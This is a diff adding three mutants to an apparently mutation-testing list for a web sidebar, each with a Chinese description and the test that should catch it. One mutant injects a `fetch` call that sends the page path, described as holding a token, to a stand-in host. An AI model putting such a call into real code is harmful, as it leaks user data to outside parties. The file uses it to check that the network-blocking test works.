@@ -81,6 +81,24 @@ MUTATIONS = [
      "'<section class=\"block\">'\n            '<h2><span class=\"num\">3</span>这道题有哪些工具</h2>'",
      "'<h2><span class=\"num\">3</span>这道题有哪些工具</h2>'",
      f"{T}::test_the_tool_table_is_its_own_block"),
+
+    ("M9 侧栏脚本偷偷发请求（token 就在地址里）",
+     UI,
+     '  var KEY = "arena.side";',
+     '  var KEY = "arena.side";\n  fetch("http://example.com/" + location.pathname);',
+     "tests/test_shell.py::test_the_script_cannot_reach_the_network"),
+
+    ("M10 Ctrl+B 不拦浏览器默认行为（会同时触发别的功能）",
+     UI,
+     "      e.preventDefault();\n      toggle();",
+     "      toggle();",
+     "tests/test_shell.py::test_ctrl_b_toggles_the_sidebar"),
+
+    ("M11 收起只藏字、不藏那一列（右边空一条）",
+     UI,
+     'body[data-side="off"] .side { display: none; }',
+     'body[data-side="off"] .side .nav { display: none; }',
+     "tests/test_shell.py::test_collapsed_state_really_hides_the_column"),
 ]
 
 
